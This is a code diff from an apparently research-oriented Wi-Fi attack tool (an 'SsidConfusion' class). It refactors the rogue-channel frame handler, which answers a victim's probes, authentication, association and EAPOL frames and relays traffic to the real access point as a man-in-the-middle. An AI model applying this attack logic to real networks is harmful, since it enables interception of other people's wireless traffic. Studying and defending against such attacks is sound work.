@@ -94,25 +94,24 @@ FrameProcess SsidConfusion::handle_mgmt_action_rogue(
 	send_to_real(raw);
 	return STOP;
 }
-void SsidConfusion::handle_rx_rogue_chan(const std::unique_ptr<PDU> &pdu, const frame_raw_t &raw) {
-	auto *dot11 = pdu->find_pdu<Dot11>();
+void SsidConfusion::handle_rx_rogue_chan(const frame_raw_t &raw) {
+	if(raw.size() < radiotap::RT_HDR_SIZE) return;
+	RadioTap rt(raw.data(), raw.size());
+	auto *dot11 = rt.find_pdu<Dot11>();
 	if(!dot11) return;
 	//filter out different channels
-	if(const auto *rt = pdu->find_pdu<RadioTap>()) {
-		if(rt->present() & RadioTap::CHANNEL &&
-			rt->channel_freq() != dot11::channel_to_freq(netconfig.rogue_channel)) {
-				return;
-			}
-	}
-	const auto [addr1, addr2] = get_addrs(*pdu, raw);
+	if(rt.present() & RadioTap::CHANNEL &&
+		rt.channel_freq() != dot11::channel_to_freq(netconfig.rogue_channel))
+		return;
+	const auto [addr1, addr2] = get_addrs(rt, raw);
 	power_mgmt_response_rogue(addr2, raw);
 	if(dot11->type() == dot11::TYPE_CTRL) return;
 	if(dot11->find_pdu<Dot11Beacon>()) return;
 	#define SOLVE_OR_CONTINUE(handle_fun) if(handle_fun) return;
-	SOLVE_OR_CONTINUE(handle_probe(addr2, pdu.get(), *dot11))
+	SOLVE_OR_CONTINUE(handle_probe(addr2, &rt, *dot11))
 	if(handle_open_auth(addr2, *dot11)) return;
 	SOLVE_OR_CONTINUE(handle_assoc_request(addr2, *dot11, raw))
-	SOLVE_OR_CONTINUE(handle_eapol_rogue(addr2, *pdu, raw))
+	SOLVE_OR_CONTINUE(handle_eapol_rogue(addr2, rt, raw))
 	#undef SOLVE_OR_CONTINUE
 	if(handle_mgmt_action_rogue(addr2, *dot11, raw)) return;
 	if(addr2 == MacAddr(sta.get(SK::mac))) {
@@ -122,7 +121,7 @@ void SsidConfusion::handle_rx_rogue_chan(const std::unique_ptr<PDU> &pdu, const 
 		   client_state.get_state() < ClientState::GotMitm)
 			client_state.update_state(ClientState::GotMitm);
 		const auto eap = components::eap_description_raw(raw);
-		display_traffic(*pdu, "Rogue channel", (eap.empty() ? "" : " [" + eap + "]") + " -- MitM'ing");
+		display_traffic(rt, "Rogue channel", (eap.empty() ? "" : " [" + eap + "]") + " -- MitM'ing");
 		send_to_real(raw);
 	}
 }
